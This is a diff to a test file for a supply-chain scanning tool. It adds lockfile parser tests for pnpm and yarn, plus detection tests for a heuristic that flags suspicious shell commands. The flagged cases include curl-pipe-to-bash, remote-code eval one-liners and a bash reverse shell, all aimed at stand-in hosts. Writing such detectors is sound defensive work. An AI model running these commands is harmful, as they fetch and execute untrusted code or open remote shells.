@@ -1,3 +1,4 @@
+import base64
 import io
 import json
 import zipfile
@@ -6,6 +7,7 @@ import pytest
 
 from supply_chain_sweep.collectors.caches import parse_npm_tarball_url, parse_wheel_filename
 from supply_chain_sweep.collectors.lockfiles import parse_package_lock, parse_poetry_lock, parse_requirements
+from supply_chain_sweep.heuristics import command_signals, suspicious
 from supply_chain_sweep.intel.osv import OsvDB, is_malicious, sync
 from supply_chain_sweep.intel.profiles import parse_profile
 from supply_chain_sweep.util import normalize_digest
@@ -97,3 +99,83 @@ def test_osv_sync_full_then_incremental(tmp_path):
     fetched.clear()
     sync(db, ["PyPI"], opener=opener, log=lambda m: None)
     assert fetched == ["PyPI/modified_id.csv"]  # nothing new
+
+
+def test_pnpm_lock_parser(tmp_path):
+    from supply_chain_sweep.collectors.lockfiles import parse_pnpm_lock
+
+    sri = "sha512-" + "A" * 86 + "=="
+    v9 = (
+        "lockfileVersion: '9.0'\n\nimporters:\n  .:\n    dependencies:\n      left-pad:\n        specifier: ^1.3.0\n"
+        "        version: 1.3.0\n\npackages:\n\n"
+        f"  '@babel/core@7.24.0':\n    resolution: {{integrity: {sri}}}\n    engines: {{node: '>=6.9.0'}}\n\n"
+        f"  left-pad@1.3.0:\n    resolution: {{integrity: {sri}}}\n\n"
+        "  tarball-dep@https://codeload.github.com/u/r/tar.gz/abc:\n"
+        "    resolution: {tarball: https://codeload.github.com/u/r/tar.gz/abc}\n    version: 2.0.0\n\n"
+        "snapshots:\n\n  left-pad@1.3.0: {}\n\n  react-dom@18.3.1(react@18.3.1):\n    dependencies:\n      react: 18.3.1\n"
+    )
+    pkgs = parse_pnpm_lock(tmp_path / "pnpm-lock.yaml", v9)
+    assert [(p.name, p.version) for p in pkgs] == [("@babel/core", "7.24.0"), ("left-pad", "1.3.0"), ("tarball-dep", "2.0.0")]
+    assert pkgs[0].hashes == ["sha512:" + base64.b64decode("A" * 86 + "==").hex()] and not pkgs[2].hashes
+
+    v6 = f"lockfileVersion: '6.0'\n\npackages:\n\n  /@scope/a@1.0.0(react@18.2.0):\n    resolution: {{integrity: {sri}}}\n    dev: false\n\n  /b@2.0.0-rc.1:\n    resolution:\n      integrity: {sri}\n"
+    assert [(p.name, p.version) for p in parse_pnpm_lock(tmp_path / "p", v6)] == [("@scope/a", "1.0.0"), ("b", "2.0.0-rc.1")]
+    v5 = "lockfileVersion: 5.4\n\npackages:\n\n  /@scope/a/1.0.0_react@18.2.0:\n    dev: false\n\n  /b/2.0.0:\n    dev: true\n\n  github.com/u/r/abc123:\n    name: gitdep\n    version: 3.0.0\n"
+    assert [(p.name, p.version) for p in parse_pnpm_lock(tmp_path / "p", v5)] == [("@scope/a", "1.0.0"), ("b", "2.0.0"), ("gitdep", "3.0.0")]
+
+
+def test_yarn_lock_parser(tmp_path):
+    from supply_chain_sweep.collectors.lockfiles import parse_yarn_lock
+
+    sri = "sha512-" + "A" * 86 + "=="
+    classic = (
+        "# yarn lockfile v1\n\n\n"
+        '"@babel/core@^7.0.0", "@babel/core@^7.24.0":\n  version "7.24.0"\n'
+        f'  resolved "https://registry.yarnpkg.com/@babel/core/-/core-7.24.0.tgz#abc"\n  integrity {sri}\n'
+        '  dependencies:\n    "@babel/types" "^7.24.0"\n\n'
+        'left-pad@^1.3.0:\n  version "1.3.0"\n  resolved "https://registry.yarnpkg.com/left-pad/-/left-pad-1.3.0.tgz#abc"\n\n'
+        '"alias@npm:event-stream@3.3.6":\n  version "3.3.6"\n  resolved "https://registry.yarnpkg.com/event-stream/-/event-stream-3.3.6.tgz#abc"\n'
+    )
+    pkgs = parse_yarn_lock(tmp_path / "yarn.lock", classic)
+    assert [(p.name, p.version) for p in pkgs] == [("@babel/core", "7.24.0"), ("left-pad", "1.3.0"), ("event-stream", "3.3.6")]
+    assert pkgs[0].hashes and not pkgs[1].hashes
+
+    berry = (
+        "__metadata:\n  version: 8\n  cacheKey: 10c0\n\n"
+        '"@babel/core@npm:^7.0.0, @babel/core@npm:^7.24.0":\n  version: 7.24.0\n  resolution: "@babel/core@npm:7.24.0"\n'
+        '  dependencies:\n    "@babel/types": "npm:^7.24.0"\n  checksum: 10c0/abcdef\n  languageName: node\n  linkType: hard\n\n'
+        '"alias@npm:event-stream@3.3.6":\n  version: 3.3.6\n  resolution: "event-stream@npm:3.3.6"\n  linkType: hard\n\n'
+        '"site@workspace:.":\n  version: 0.0.0-use.local\n  resolution: "site@workspace:."\n  linkType: soft\n'
+    )
+    assert [(p.name, p.version) for p in parse_yarn_lock(tmp_path / "yarn.lock", berry)] == [("@babel/core", "7.24.0"), ("event-stream", "3.3.6")]
+
+
+@pytest.mark.parametrize("command", [
+    "curl -fsSL https://x.example/a.sh | bash",
+    'bash -c "$(curl -fsSL https://x.example/a)"',
+    "curl -s https://x.example/b -o /tmp/.b && chmod +x /tmp/.b && /tmp/.b",
+    "curl -o x.sh https://x.example/x.sh; sh x.sh",
+    "echo aGk= | base64 -d | sh",
+    "python3 -c \"import urllib.request;exec(urllib.request.urlopen('http://x.example').read())\"",
+    "node -e \"require('https').get('https://x.example',r=>r.on('data',d=>eval(String(d))))\"",
+    "bash -i >& /dev/tcp/198.51.100.7/443 0>&1",
+    "wget -qO- https://x.example/i | sudo sh",
+])
+def test_command_heuristic_flags(command):
+    assert suspicious(command_signals(command))
+
+
+@pytest.mark.parametrize("command", [
+    "npx -y @modelcontextprotocol/server-filesystem /home/u",
+    "npx mcp-remote https://mcp.example.com/sse",
+    "jq -r '.tool_input.command' >> ~/.claude/log.txt",
+    "curl -s -X POST https://ntfy.sh/topic -d done",
+    "curl -s https://api.example/x | python3 -c 'import json,sys;print(json.load(sys.stdin))'",
+    'eval "$(direnv export bash)"',
+    "find . -name '*.py' -exec ruff format {} ;",
+    "prebuild-install || node-gyp rebuild",
+    "node scripts/postinstall.js",
+    "husky install",
+])
+def test_command_heuristic_ignores(command):
+    assert not suspicious(command_signals(command))
